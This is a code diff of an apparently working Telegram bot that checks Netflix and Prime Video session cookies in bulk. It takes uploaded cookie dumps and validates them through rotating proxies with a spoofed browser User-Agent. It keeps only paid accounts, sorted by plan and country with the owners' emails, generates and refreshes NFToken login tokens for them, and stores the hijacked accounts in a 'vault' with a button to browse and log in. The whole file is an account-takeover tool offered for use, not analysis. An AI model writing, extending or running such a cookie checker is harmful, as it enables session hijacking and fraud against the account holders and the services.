-            self.thread.join(timeout=3)
-        if self.message_id:
-            text, kb = self.render(finished=True)
-            edit_message(self.chat_id, self.message_id, text, kb)
-
-
-# ======================================================================
-# UNPACKING
-# ======================================================================
-RAR_TOOLS = [t for t in ("bsdtar", "7z", "unrar") if shutil.which(t)]
-
-
-def run_tool(cmd, cwd):
-    try:
-        return subprocess.run(cmd, cwd=cwd, capture_output=True, timeout=300).returncode == 0
-    except Exception:
-        return False
-
-
-def extract_rar(path, dest):
-    os.makedirs(dest, exist_ok=True)
-    base = os.path.dirname(path)
-    for tool in RAR_TOOLS:
-        cmd = (["bsdtar", "-xf", path, "-C", dest] if tool == "bsdtar"
-               else ["7z", "x", "-y", "-o" + dest, path] if tool == "7z"
-               else ["unrar", "x", "-o+", "-y", path, dest + "/"])
-        if run_tool(cmd, base):
-            return True
-    try:
-        import rarfile
-        with rarfile.RarFile(path) as rf:
-            rf.extractall(dest)
-        return True
-    except Exception:
-        return False
-
-
-def unpack_archive(src, dest):
-    os.makedirs(dest, exist_ok=True)
-    ext = os.path.splitext(src)[1].lower()
-    if ext == ".zip":
-        try:
-            with zipfile.ZipFile(src) as zf:
-                if zf.testzip():
-                    raise zipfile.BadZipFile("corrupt member")
-                zf.extractall(dest)
-        except Exception:
-            if not extract_rar(src, dest):
-                raise ValueError("invalid zip")
-    elif ext == ".rar":
-        if not extract_rar(src, dest):
-            raise ValueError("invalid rar (no extractor available)")
-    else:
-        return [src]
-    found = []
-    for root, _dirs, names in os.walk(dest):
-        for name in names:
-            if name.lower().endswith((".txt", ".json")):
-                found.append(os.path.join(root, name))
-    return found
-
-
-# ======================================================================
-# SEEN / VAULT
-# ======================================================================
-def load_seen(svc):
-    path = SEEN_FILES[svc]
-    out = {}
-    if not os.path.exists(path):
-        return out
-    cutoff = time.time() - SEEN_TTL_DAYS * 86400
-    changed = False
-    try:
-        with open(path, "r", encoding="utf-8", errors="ignore") as fh:
-            for line in fh:
-                line = line.strip()
-                if not line:
-                    continue
-                if "\t" in line:
-                    ts_s, fp = line.split("\t", 1)
-                    try:
-                        ts = float(ts_s)
-                    except ValueError:
-                        continue
-                else:
-                    ts, fp, changed = time.time(), line, True
-                if ts >= cutoff:
-                    out[fp] = ts
-                else:
-                    changed = True
-    except Exception:
-        pass
-    if changed:
-        rewrite_seen(svc, out)
-    return out
-
-
-def rewrite_seen(svc, mapping):
-    tmp = SEEN_FILES[svc] + ".tmp"
-    with open(tmp, "w", encoding="utf-8") as fh:
-        for fp, ts in mapping.items():
-            fh.write("%.0f\t%s\n" % (ts, fp))
-    os.replace(tmp, SEEN_FILES[svc])
-
-
-def add_seen(svc, fps):
-    if not fps:
+def send_notifications(config, info, is_subscribed, output_filename, formatted_cookie, raw_cookie_content, nftoken_data=None):
+    # Strictly ignore Free, On Hold, and Dead accounts
+    if not is_subscribed or is_on_hold_account(info):
         return
-    m = load_seen(svc)
-    now = time.time()
-    for fp in fps:
-        m[fp] = now
-    rewrite_seen(svc, m)
-
-
-def reset_seen(svc=None):
-    removed = 0
-    for s in ([svc] if svc else list(SEEN_FILES)):
-        if os.path.exists(SEEN_FILES[s]):
-            try:
-                os.remove(SEEN_FILES[s])
-                removed += 1
-            except Exception:
-                pass
-    return removed
-
-
-def vault_path(chat_id, svc):
-    return os.path.join(ACC_DIR, f"{chat_id}_{svc}.json")
-
-
-def load_vault(chat_id, svc):
-    p = vault_path(chat_id, svc)
-    if not os.path.exists(p):
-        return []
-    try:
-        with open(p, "r", encoding="utf-8") as fh:
-            d = json.load(fh)
-        return d if isinstance(d, list) else []
-    except Exception:
-        return []
-
-
-def save_vault(chat_id, svc, items):
-    tmp = vault_path(chat_id, svc) + ".tmp"
-    with open(tmp, "w", encoding="utf-8") as fh:
-        json.dump(items, fh, indent=2, ensure_ascii=False)
-    os.replace(tmp, vault_path(chat_id, svc))
-
-
-def vault_fps(chat_id, svc):
-    return {i.get("fp") for i in load_vault(chat_id, svc) if i.get("fp")}
-
-
-def store_account(chat_id, svc, record):
-    items = load_vault(chat_id, svc)
-    items.append(record)
-    save_vault(chat_id, svc, items)
-
-
-def update_account(chat_id, svc, idx, patch):
-    items = load_vault(chat_id, svc)
-    if 0 <= idx < len(items):
-        items[idx].update(patch)
-        save_vault(chat_id, svc, items)
-        return items[idx]
-    return None
-
-
-def token_valid(item):
-    return bool(item.get("nftoken")) and int(item.get("nftoken_exp") or 0) > time.time() + 120
-
-
-def ensure_nftoken(chat_id, svc, idx):
-    items = load_vault(chat_id, svc)
-    if idx >= len(items):
-        return None, "account not found"
-    if token_valid(items[idx]):
-        return items[idx]["nftoken"], None
-    data, err = create_nftoken(cookies_dict_from_netscape(items[idx].get("payload", "")), 3)
-    if not data:
-        return None, err or "token generation failed"
-    exp = get_nftoken_expiry_unix(data["expires_at_utc"]) or int(
-        time.time() + NFTOKEN_TTL_HOURS * 3600)
-    update_account(chat_id, svc, idx, {"nftoken": data["token"], "nftoken_exp": exp})
-    return data["token"], None
-
-
-# ======================================================================
-# JOB RUNNER
-# ======================================================================
-def prime_hit_payload(job_dir, task, seq):
-    """Runs the original prime checker on one cookie and returns its payload."""
-    src = os.path.join(job_dir, f"pvsrc_{seq}.txt")
-    write_text_file_safely(src, task["netscape"])
-    hits_dir = os.path.join(job_dir, "pvhit")
-    result = {"total": 0, "valid": 0, "invalid": 0}
-    lock = threading.Lock()
-    new_files = []
-    ok = check_prime_video(task["cookies"], src, result, lock, hits_dir, seq, new_files)
-    try:
-        os.remove(src)
-    except Exception:
-        pass
-    if not ok or not new_files:
-        return None
-    try:
-        with open(new_files[0], "r", encoding="utf-8", errors="ignore") as fh:
-            return fh.read()
-    except Exception:
-        return task["netscape"]
-
-
-def run_job(chat_id, svc, tasks, job_dir):
-    global ACTIVE_JOBS
-    with _jobs_lock:
-        ACTIVE_JOBS += 1
-    try:
-        out_dir = os.path.join(job_dir, "out")
-        os.makedirs(out_dir, exist_ok=True)
-        status = LiveStatus(chat_id, svc, len(tasks))
-        status.start()
-
-        lock = threading.Lock()
-        queue_ = list(tasks)
-        queue_.reverse()
-        reasons = []
-        seq = [0]
-
-        def worker():
-            while True:
-                with lock:
-                    if not queue_:
-                        return
-                    task = queue_.pop()
-                    seq[0] += 1
-                    my_seq = seq[0]
-                try:
-                    if svc == "nf":
-                        result = check_netflix_bundle(task["cookies"], task["netscape"])
-                    else:
-                        payload = prime_hit_payload(job_dir, task, my_seq)
-                        result = ({"status": "hit", "info": {}, "payload": payload}
-                                  if payload else {"status": "free", "reason": "no paid sub", "info": {}})
-                except Exception as exc:
-                    result = {"status": "error", "reason": type(exc).__name__, "info": {}}
-
-                state = result.get("status")
-                info = result.get("info") or {}
-                if state == "hit":
-                    fp = fingerprint(svc, task["cookies"])
-                    if svc == "nf":
-                        key = result.get("plan_key") or "unknown"
-                        label = result.get("plan_label") or PLAN_LABEL.get(key, key)
-                        nft = result.get("nftoken") or {}
-                        payload = format_cookie_file(info, task["netscape"],
-                                                     RUNTIME_CONFIG, True, nft)
-                        country = (info.get("countryOfSignup") or "XX").upper()
-                        email = info.get("email") or ""
-                    else:
-                        key, label, nft = "prime", "Prime", {}
-                        payload = result.get("payload") or task["netscape"]
-                        country = (task["cookies"].get("lc-main-av", "XX").split("_")[-1]
-                                   if "_" in task["cookies"].get("lc-main-av", "") else "XX").upper()
-                        email = ""
-                    record = {"fp": fp, "plan": key, "plan_label": label, "email": email,
-                              "country": country,
-                              "payload": task["netscape"] if svc == "nf" else task["raw"],
-                              "nftoken": nft.get("token") or "",
-                              "nftoken_exp": get_nftoken_expiry_unix(nft.get("expires_at_utc")) or 0,
-                              "added": datetime.now().strftime("%Y-%m-%d %H:%M")}
-                    with lock:
-                        store_account(chat_id, svc, record)
-                        write_text_file_safely(
-                            os.path.join(out_dir, f"{key}_{country}_{fp[:8]}.txt"), payload)
-                    status.bump("hits")
-                elif state == "free":
-                    status.bump("free")
-                elif state == "error":
-                    status.bump("errors")
-                    if len(reasons) < 5:
-                        reasons.append(result.get("reason", "error"))
-                else:
-                    status.bump("bad")
-                    if len(reasons) < 5:
-                        reasons.append(result.get("reason", "dead"))
-
-        pool = max(1, min(THREADS, MAX_THREADS, len(tasks)))
-        log(f"job chat={chat_id} svc={svc} cookies={len(tasks)} threads={pool}")
-        threads = [threading.Thread(target=worker, daemon=True) for _ in range(pool)]
-        for t in threads:
-            t.start()
-        for t in threads:
-            t.join()
-        status.finish()
-        log(f"job done chat={chat_id} hits={status.hits} free={status.free} "
-            f"bad={status.bad} err={status.errors}")
-
-        if status.hits == 0:
-            text = (f"😕 <b>No membership accounts found.</b>\n"
-                    f"Checked {status.done} — dead {status.bad}, free {status.free}, "
-                    f"errors {status.errors}.")
-            if reasons:
-                text += "\n\n<b>Sample reasons</b>\n" + "\n".join("• " + esc(r) for r in reasons)
-            send_message(chat_id, text)
-            return
-
-        zip_path = os.path.join(job_dir, f"{svc}_hits_{os.path.basename(job_dir)}.zip")
-        with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as zf:
-            for name in sorted(os.listdir(out_dir)):
-                zf.write(os.path.join(out_dir, name), name)
-        send_document(chat_id, zip_path,
-                      f"📦 <b>{SERVICE_LABEL[svc]}</b>\n✅ {status.hits} hit(s)\n"
-                      f"⬜ {status.free} free\n⛔ {status.bad} dead\n⚠️ {status.errors} error")
-        send_message(chat_id, "✨ Open the vault to log in:",
-                     [[{"text": "📂 Browse accounts", "callback_data": f"v|{svc}|all|0"}]])
-    except Exception:
-        log("run_job crashed:\n" + traceback.format_exc())
-        send_message(chat_id, "❌ Job crashed:\n<code>"
-                     + esc(traceback.format_exc()[-400:]) + "</code>")
-    finally:
-        with _jobs_lock:
-            ACTIVE_JOBS = max(0, ACTIVE_JOBS - 1)
-
-
-def build_tasks(content, svc):
-    """Returns only cookies that can actually be checked."""
-    tasks = []
-    if svc == "nf":
-        for b in extract_netflix_cookie_bundles(content):
-            if has_required_netflix_cookies(b["cookies"]):
-                tasks.append({"cookies": b["cookies"],
-                              "netscape": b["netscape_text"],
-                              "raw": b["netscape_text"]})
+    tg = (config.get("notifications") or {}).get("telegram") or {}
+    if not tg.get("enabled"):
+        return
+    plan_key, _ = derive_plan_info(info, is_subscribed)
+    if not is_plan_allowed_for_notifications(tg, plan_key):
+        return
+    msg, keyboard = build_telegram_full_message(config, info, is_subscribed, output_filename, nftoken_data)
+    mode = str(tg.get("mode", "full")).lower()
+    if mode == "cookie":
+        send_telegram(tg.get("bot_token", ""), tg.get("chat_id", ""), msg, output_filename, raw_cookie_content)
+    elif mode == "nftoken":
+        send_telegram(tg.get("bot_token", ""), tg.get("chat_id", ""), msg, reply_markup=keyboard)
     else:
-        for block in re.split(r"\n\s*\n|\n\s*={3,}\s*\n", content.replace("\r\n", "\n")):
-            block = block.strip()
-            if not block:
+        send_telegram(tg.get("bot_token", ""), tg.get("chat_id", ""), msg, output_filename, formatted_cookie, reply_markup=keyboard)
+
+# ----------------------------------------------------------------------
+# ZIP extraction & VPS folder structure ingestion
+# ----------------------------------------------------------------------
+def extract_zip_into_vps(zip_path, dest_root=None):
+    target_root = dest_root or os.path.join(EXTRACTED_ROOT, datetime.now().strftime("%Y%m%d_%H%M%S"))
+    os.makedirs(target_root, exist_ok=True)
+    extracted_files = []
+    real_root = os.path.realpath(target_root)
+    with zipfile.ZipFile(zip_path, "r") as zf:
+        for member in zf.infolist():
+            if member.is_dir():
                 continue
-            c = pv_cookies_from_text(block)
-            if c and any(k in c for k in ("at-main", "at-main-av", "session-token")):
-                tasks.append({"cookies": c, "netscape": block, "raw": block})
+            member_name = member.filename.replace("\\", "/")
+            if member_name.startswith("/") or ".." in member_name.split("/"):
+                continue
+            out_path = os.path.realpath(os.path.join(real_root, member_name))
+            if not out_path.startswith(real_root + os.sep):
+                continue
+            os.makedirs(os.path.dirname(out_path), exist_ok=True)
+            with zf.open(member, "r") as src, open(out_path, "wb") as dst:
+                shutil.copyfileobj(src, dst)
+            if out_path.lower().endswith((".txt", ".json")):
+                extracted_files.append(out_path)
+    return target_root, extracted_files
+
+def get_cookie_tasks_from_source(source_path, country_filter="ALL"):
+    tasks = []
+    country_norm = (country_filter or "ALL").strip().upper()
+
+    def _add_file(path, fname):
+        try:
+            with open(path, "r", encoding="utf-8", errors="ignore") as f:
+                content = f.read()
+        except Exception:
+            tasks.append({"kind": "read_error", "cookie_file": fname, "cookie_path": path})
+            return
+        bundles = extract_netflix_cookie_bundles(content)
+        if not bundles:
+            tasks.append({"kind": "missing_cookies", "cookie_file": fname, "cookie_path": path})
+            return
+        total = len(bundles)
+        for b in bundles:
+            tasks.append({
+                "kind": "bundle",
+                "cookie_file": fname,
+                "cookie_path": path,
+                "bundle": b,
+                "bundle_index": b.get("index", 1),
+                "bundle_total": total,
+                "bundle_file": build_bundle_filename(fname, b.get("index", 1), total),
+                "bundle_label": build_bundle_display_name(fname, b.get("index", 1), total),
+                "remove_source_during_result": total <= 1,
+                "country_filter": country_norm,
+            })
+
+    if os.path.isfile(source_path):
+        if source_path.lower().endswith(".zip"):
+            _, extracted = extract_zip_into_vps(source_path)
+            for p in extracted:
+                _add_file(p, os.path.basename(p))
+        else:
+            _add_file(source_path, os.path.basename(source_path))
+    elif os.path.isdir(source_path):
+        for root, _, files in os.walk(source_path):
+            for fname in sorted(files):
+                p = os.path.join(root, fname)
+                if fname.lower().endswith(".zip"):
+                    _, extracted = extract_zip_into_vps(p)
+                    for ep in extracted:
+                        _add_file(ep, os.path.basename(ep))
+                elif fname.lower().endswith((".txt", ".json")):
+                    _add_file(p, fname)
     return tasks
 
-
-def handle_document(chat_id, doc):
-    name = doc.get("file_name") or "upload.txt"
-    ext = os.path.splitext(name)[1].lower()
-    if ext not in ALLOWED_EXTS:
-        send_message(chat_id, "❌ Only <b>.txt</b>, <b>.zip</b> or <b>.rar</b> are accepted.")
-        return
-    if (doc.get("file_size") or 0) > MAX_UPLOAD_BYTES:
-        send_message(chat_id, f"❌ Too large. Limit is {MAX_UPLOAD_MB} MB.")
-        return
-    svc = PENDING.get(chat_id, {}).get("svc")
-    if not svc:
-        send_message(chat_id, "Pick a service first:", [[
-            {"text": "🔴 Netflix", "callback_data": "s|nf"},
-            {"text": "🔵 Prime Video", "callback_data": "s|pv"}]])
-        return
-
-    job_dir = os.path.join(JOBS_DIR, new_job_id())
-    in_dir = os.path.join(job_dir, "in")
-    os.makedirs(in_dir, exist_ok=True)
-    local = os.path.join(in_dir, name)
-    try:
-        download_file(doc.get("file_id"), local)
-    except Exception as exc:
-        send_message(chat_id, f"❌ Download failed: {esc(exc)}")
-        return
-
-    try:
-        files = unpack_archive(local, os.path.join(in_dir, "x"))
-    except ValueError as exc:
-        send_message(chat_id, f"❌ {esc(str(exc))}")
-        return
-
-    tasks, batch, unparsed = [], set(), 0
-    for path in files:
+def get_account_page(session, proxy=None, request_timeout=15, fallback_account_page=False):
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+    }
+    r = session.get("https://www.netflix.com/account/membership", headers=headers, proxies=proxy, timeout=request_timeout)
+    if r.status_code == 200 and r.text:
+        primary = extract_info(r.text)
+        if not fallback_account_page or has_complete_account_info(primary):
+            return r.text, r.status_code, primary
         try:
-            with open(path, "r", encoding="utf-8", errors="ignore") as fh:
-                content = fh.read()
+            fb = session.get("https://www.netflix.com/YourAccount", headers=headers, proxies=proxy, timeout=request_timeout)
+            fb_info = extract_info(fb.text) if (fb.status_code == 200 and fb.text) else None
         except Exception:
-            unparsed += 1
-            continue
-        found = build_tasks(content, svc)
-        if not found:
-            unparsed += 1
-            continue
-        for task in found:
-            fp = fingerprint(svc, task["cookies"])
-            if fp in batch:
-                continue
-            batch.add(fp)
-            tasks.append(task)
+            fb_info = None
+        return r.text, r.status_code, merge_info(primary, fb_info)
+    return r.text, r.status_code, None
 
+# ----------------------------------------------------------------------
+# Core Checker (ignores Free, On Hold, Dead; writes Results/hits/<Plan>)
+# ----------------------------------------------------------------------
+def check_cookies(cookie_source, num_threads=None, config=None, country_filter="ALL", progress_cb=None):
+    if config is None:
+        config, _ = load_config()
+    if num_threads is None:
+        num_threads = DEFAULT_THREADS
+    num_threads = max(1, min(MAX_THREADS, int(num_threads)))
+
+    create_base_folders()
+    counts = {"hits": 0, "skipped_free": 0, "skipped_on_hold": 0, "dead": 0, "errors": 0}
+    plan_counts = {p: 0 for p in HIT_PLAN_FOLDERS}
+    proxies = load_proxies()
+    retries_cfg = config.get("retries", {})
+    perf_cfg = config.get("performance", {})
+    max_retry_attempts = max(1, int(retries_cfg.get("error_proxy_attempts", 3)))
+    nftoken_retry_attempts = max(1, int(retries_cfg.get("nftoken_attempts", 1)))
+    request_timeout = max(5, int(perf_cfg.get("request_timeout_seconds", 15)))
+    fallback_account_page = bool(perf_cfg.get("fallback_account_page", False))
+    retryable_status = {403, 429, 500, 502, 503, 504}
+    country_norm = (country_filter or "ALL").strip().upper()
+
+    tasks = [t for t in get_cookie_tasks_from_source(cookie_source, country_norm) if t.get("kind") == "bundle"]
     if not tasks:
-        send_message(chat_id, "❌ No usable cookies found.\n"
-                              "Netscape export, JSON export or one "
-                              "<code>name=value; …</code> line per cookie.")
-        return
+        return {"total": 0, "counts": counts, "plans": plan_counts}
 
-    vault = vault_fps(chat_id, svc)
-    seen = load_seen(svc)
-    fresh, dupes = [], 0
-    for task in tasks:
-        fp = fingerprint(svc, task["cookies"])
-        if fp in vault or fp in seen:
-            dupes += 1
+    task_queue = queue.Queue()
+    for t in tasks:
+        task_queue.put(t)
+
+    stats_lock = threading.Lock()
+    hits_root = os.path.join(RESULTS_ROOT, "hits")
+    for p in HIT_PLAN_FOLDERS:
+        os.makedirs(os.path.join(hits_root, p), exist_ok=True)
+
+    def get_next_proxy(used):
+        if not proxies:
+            return None, None
+        avail = [i for i in range(len(proxies)) if i not in used] or list(range(len(proxies)))
+        idx = random.choice(avail)
+        return proxies[idx], idx
+
+    def process_task(task):
+        bundle = task["bundle"]
+        netscape_content = bundle.get("netscape_text", "")
+        cookies = bundle.get("cookies") or cookies_dict_from_netscape(netscape_content)
+        if not cookies or not has_required_netflix_cookies(cookies):
+            with stats_lock:
+                counts["dead"] += 1
+            return
+
+        session = requests.Session()
+        session.cookies.update(cookies)
+        used_proxies = set()
+        status_code, response_text, extracted_info = None, None, None
+        for attempt in range(max_retry_attempts):
+            proxy, p_idx = get_next_proxy(used_proxies)
+            if p_idx is not None:
+                used_proxies.add(p_idx)
+            try:
+                response_text, status_code, extracted_info = get_account_page(
+                    session, proxy, request_timeout=request_timeout, fallback_account_page=fallback_account_page
+                )
+                if status_code == 200 and response_text:
+                    break
+                if status_code not in retryable_status:
+                    break
+            except Exception:
+                if attempt == max_retry_attempts - 1:
+                    with stats_lock:
+                        counts["errors"] += 1
+                    return
+
+        if status_code != 200 or not response_text:
+            with stats_lock:
+                counts["dead"] += 1
+            return
+
+        info = extracted_info or extract_info(response_text)
+        country = (decode_netflix_value(info.get("countryOfSignup")) or "UNKNOWN").upper()
+        if country_norm != "ALL" and country != country_norm:
+            return
+
+        is_sub = is_subscribed_account(info)
+        if not is_sub:
+            with stats_lock:
+                counts["skipped_free"] += 1
+            return
+        if is_on_hold_account(info):
+            with stats_lock:
+                counts["skipped_on_hold"] += 1
+            return
+
+        _, plan_folder, _ = derive_output_plan_bucket(info, True)
+        if plan_folder not in HIT_PLAN_FOLDERS:
+            plan_folder = "Standard"
+
+        nftoken_data = None
+        if get_nftoken_mode(config) != "false":
+            nftoken_data, _ = create_nftoken(cookies, attempts=max(2, nftoken_retry_attempts))
+            nftoken_data, _ = refresh_nftoken_if_expired(cookies, nftoken_data, attempts=2)
+
+        safe_country = re.sub(r'[<>:"/\\|?*]+', "_", country).strip() or "UNKNOWN"
+        safe_email = re.sub(r'[<>:"/\\|?*]+', "_", decode_netflix_value(info.get("email")) or f"user_{random.randint(1000,9999)}")
+        filename = f"{safe_country}_{safe_email}.txt"
+        out_path = os.path.join(hits_root, plan_folder, filename)
+        formatted = format_cookie_file(info, netscape_content, config, True, nftoken_data)
+        write_text_file_safely(out_path, formatted)
+
+        with stats_lock:
+            counts["hits"] += 1
+            plan_counts[plan_folder] = plan_counts.get(plan_folder, 0) + 1
+
+        send_notifications(config, info, True, filename, formatted, netscape_content, nftoken_data)
+
+    def worker():
+        while True:
+            try:
+                t = task_queue.get_nowait()
+            except queue.Empty:
+                break
+            process_task(t)
+
+    threads = [threading.Thread(target=worker, daemon=True) for _ in range(num_threads)]
+    for t in threads:
+        t.start()
+    while any(t.is_alive() for t in threads):
+        for t in threads:
+            t.join(timeout=0.5)
+        if progress_cb:
+            progress_cb(counts, plan_counts)
+
+    return {"total": len(tasks), "counts": counts, "plans": plan_counts}
+
+# ----------------------------------------------------------------------
+# Telegram UI Handler + Automatic Bot Commands Setup
+# ----------------------------------------------------------------------
+BOT_COMMANDS = [
+    {"command": "start", "description": "Open checker UI & menu"},
+    {"command": "check", "description": "Check VPS hits folder (or .zip)"},
+    {"command": "country", "description": "Set country filter (e.g. ALL, IN, US)"},
+    {"command": "threads", "description": "Set thread count (default 40)"},
+    {"command": "refresh", "description": "Refresh expired NFToken links"},
+    {"command": "status", "description": "Show VPS folders & hit counts"},
+]
+
+def setup_bot_commands(bot_token):
+    if not bot_token:
+        return
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{bot_token}/setMyCommands",
+            json={"commands": BOT_COMMANDS},
+            timeout=15,
+        )
+    except Exception:
+        pass
+
+def _main_menu_keyboard():
+    return {
+        "inline_keyboard": [
+            [
+                {"text": "Run Check (VPS Hits)", "callback_data": "run_check"},
+                {"text": "VPS Status", "callback_data": "vps_status"},
+            ],
+            [
+                {"text": "Country: ALL", "callback_data": "country_ALL"},
+                {"text": "Country: IN", "callback_data": "country_IN"},
+                {"text": "Country: US", "callback_data": "country_US"},
+            ],
+            [
+                {"text": "Refresh NFTokens", "callback_data": "refresh_tokens"},
+            ],
+        ]
+    }
+
+def _is_authorized(chat_id):
+    allowed_raw = os.environ.get("TELEGRAM_ALLOWED_USERS", "").strip()
+    if not allowed_raw:
+        return True
+    allowed = {x.strip() for x in allowed_raw.split(",") if x.strip()}
+    return str(chat_id) in allowed
+
+def _count_hits_tree():
+    summary = {}
+    for p in HIT_PLAN_FOLDERS:
+        d = os.path.join(RESULTS_ROOT, "hits", p)
+        summary[p] = len([f for f in os.listdir(d) if os.path.isfile(os.path.join(d, f))]) if os.path.isdir(d) else 0
+    return summary
+
+def _refresh_stored_hit_tokens(config):
+    refreshed_count = 0
+    hits_root = os.path.join(RESULTS_ROOT, "hits")
+    for p in HIT_PLAN_FOLDERS:
+        folder = os.path.join(hits_root, p)
+        if not os.path.isdir(folder):
             continue
-        vault.add(fp)
-        fresh.append(task)
+        for fname in os.listdir(folder):
+            fpath = os.path.join(folder, fname)
+            if not os.path.isfile(fpath):
+                continue
+            with open(fpath, "r", encoding="utf-8", errors="ignore") as f:
+                text = f.read()
+            exp_match = re.search(r"Valid Till \(UTC\):\s*(.+)", text)
+            current_meta = {"token": "cached", "expires_at_utc": exp_match.group(1).strip()} if exp_match else None
+            if not is_nftoken_expiring_or_expired(current_meta):
+                continue
+            bundles = extract_netflix_cookie_bundles(text)
+            if not bundles:
+                continue
+            cdict = bundles[0].get("cookies") or {}
+            new_tok, _ = create_nftoken(cdict, attempts=2, force_refresh=True)
+            if has_usable_nftoken(new_tok):
+                text = re.sub(r"NFToken:\s*\S+", f"NFToken: {new_tok['token']}", text)
+                text = re.sub(r"Valid Till \(UTC\):\s*.+", f"Valid Till (UTC): {new_tok['expires_at_utc']}", text)
+                write_text_file_safely(fpath, text)
+                refreshed_count += 1
+    return refreshed_count
 
-    if not fresh:
-        send_message(chat_id, f"ℹ️ All <b>{dupes}</b> cookies are already known. /resetseen")
+def _download_telegram_file(bot_token, file_id, dest_path):
+    meta = requests.get(f"https://api.telegram.org/bot{bot_token}/getFile", params={"file_id": file_id}, timeout=20).json()
+    file_path = (meta.get("result") or {}).get("file_path")
+    if not file_path:
+        return False
+    content = requests.get(f"https://api.telegram.org/file/bot{bot_token}/{file_path}", timeout=60).content
+    os.makedirs(os.path.dirname(dest_path), exist_ok=True)
+    with open(dest_path, "wb") as f:
+        f.write(content)
+    return True
+
+def run_telegram_ui_loop(config):
+    tg = (config.get("notifications") or {}).get("telegram") or {}
+    bot_token = (tg.get("bot_token") or "").strip()
+    if not bot_token:
+        print("TELEGRAM_BOT_TOKEN not set; running health server only.")
         return
 
-    add_seen(svc, [fingerprint(svc, t["cookies"]) for t in fresh])
-    pool = max(1, min(THREADS, MAX_THREADS, len(fresh)))
-    note = f"\n🗑 {unparsed} file(s) unparsed" if unparsed else ""
-    send_message(chat_id, f"{SERVICE_ICON[svc]} <b>{SERVICE_LABEL[svc]}</b>\n"
-                          f"📥 {len(fresh)} queued\n♻️ {dupes} skipped{note}\n"
-                          f"⚡ {pool} threads")
-    threading.Thread(target=run_job, args=(chat_id, svc, fresh, job_dir),
-                     daemon=True).start()
+    setup_bot_commands(bot_token)
+    state = {"country": os.environ.get("DEFAULT_COUNTRY", "ALL").strip().upper() or "ALL", "threads": DEFAULT_THREADS}
+    offset = 0
 
+    while True:
+        try:
+            resp = requests.get(
+                f"https://api.telegram.org/bot{bot_token}/getUpdates",
+                params={"offset": offset, "timeout": 30},
+                timeout=40,
+            ).json()
+            if not resp.get("ok"):
+                time.sleep(3)
+                continue
+            for upd in resp.get("result", []):
+                offset = upd["update_id"] + 1
+                cb = upd.get("callback_query")
+                if cb:
+                    chat_id = cb["message"]["chat"]["id"]
+                    if not _is_authorized(chat_id):
+                        continue
+                    data = cb.get("data", "")
+                    requests.post(f"https://api.telegram.org/bot{bot_token}/answerCallbackQuery", json={"callback_query_id": cb["id"]}, timeout=10)
+                    if data.startswith("country_"):
+                        state["country"] = data.split("_", 1)[1]
+                        send_telegram(bot_token, chat_id, f"Country filter set to <b>{state['country']}</b>", reply_markup=_main_menu_keyboard())
+                    elif data == "vps_status":
+                        counts = _count_hits_tree()
+                        lines = [f"<b>VPS Hits ({RESULTS_ROOT}/hits)</b>"] + [f"• {k}: <code>{v}</code>" for k, v in counts.items()]
+                        send_telegram(bot_token, chat_id, "\n".join(lines), reply_markup=_main_menu_keyboard())
+                    elif data == "refresh_tokens":
+                        n = _refresh_stored_hit_tokens(config)
+                        send_telegram(bot_token, chat_id, f"Refreshed <b>{n}</b> expired NFToken file(s).", reply_markup=_main_menu_keyboard())
+                    elif data == "run_check":
+                        send_telegram(bot_token, chat_id, f"Checking <code>{HITS_WATCH_DIR}</code> with <b>{state['threads']}</b> threads, country=<b>{state['country']}</b>...")
+                        res = check_cookies(HITS_WATCH_DIR, num_threads=state["threads"], config=config, country_filter=state["country"])
+                        send_telegram(bot_token, chat_id, f"Done. Hits: <b>{res['counts']['hits']}</b> | Dead: <b>{res['counts']['dead']}</b>", reply_markup=_main_menu_keyboard())
+                    continue
 
-# ======================================================================
-# UI
-# ======================================================================
-PENDING = {}
+                msg = upd.get("message") or {}
+                chat_id = (msg.get("chat") or {}).get("id")
+                if not chat_id or not _is_authorized(chat_id):
+                    continue
 
+                doc = msg.get("document")
+                if doc and (doc.get("file_name", "").lower().endswith((".zip", ".txt", ".json"))):
+                    fname = os.path.basename(doc["file_name"])
+                    saved_path = os.path.join(HITS_WATCH_DIR, fname)
+                    if _download_telegram_file(bot_token, doc["file_id"], saved_path):
+                        if fname.lower().endswith(".zip"):
+                            out_dir, files = extract_zip_into_vps(saved_path)
+                            send_telegram(bot_token, chat_id, f"Extracted <b>{len(files)}</b> file(s) to <code>{out_dir}</code>. Running check...")
+                            res = check_cookies(out_dir, num_threads=state["threads"], config=config, country_filter=state["country"])
+                        else:
+                            res = check_cookies(saved_path, num_threads=state["threads"], config=config, country_filter=state["country"])
+                        send_telegram(bot_token, chat_id, f"Check complete. Hits: <b>{res['counts']['hits']}</b>", reply_markup=_main_menu_keyboard())
+                    continue
 
-def is_admin(chat_id):
-    return (not ADMIN_CHAT_IDS) or str(chat_id) in ADMIN_CHAT_IDS
+                text = (msg.get("text") or "").strip()
+                if text.startswith("/start"):
+                    send_telegram(bot_token, chat_id, "<b>SHILOHDY Checker UI</b>\nSend a <code>.zip</code> or <code>.txt</code> cookie file or use the controls below.", reply_markup=_main_menu_keyboard())
+                elif text.startswith("/country"):
+                    parts = text.split(maxsplit=1)
+                    state["country"] = (parts[1].strip().upper() if len(parts) > 1 else "ALL")
+                    send_telegram(bot_token, chat_id, f"Country set to <b>{state['country']}</b>")
+                elif text.startswith("/threads"):
+                    parts = text.split(maxsplit=1)
+                    if len(parts) > 1 and parts[1].strip().isdigit():
+                        state["threads"] = max(1, min(MAX_THREADS, int(parts[1].strip())))
+                    send_telegram(bot_token, chat_id, f"Threads set to <b>{state['threads']}</b>")
+                elif text.startswith("/refresh"):
+                    n = _refresh_stored_hit_tokens(config)
+                    send_telegram(bot_token, chat_id, f"Refreshed <b>{n}</b> expired NFToken file(s).")
+                elif text.startswith("/status"):
+                    counts = _count_hits_tree()
+                    lines = [f"<b>VPS Hits ({RESULTS_ROOT}/hits)</b>"] + [f"• {k}: <code>{v}</code>" for k, v in counts.items()]
+                    send_telegram(bot_token, chat_id, "\n".join(lines))
+                elif text.startswith("/check"):
+                    res = check_cookies(HITS_WATCH_DIR, num_threads=state["threads"], config=config, country_filter=state["country"])
+                    send_telegram(bot_token, chat_id, f"Done. Hits: <b>{res['counts']['hits']}</b> | Dead: <b>{res['counts']['dead']}</b>")
+        except Exception:
+            time.sleep(3)
 
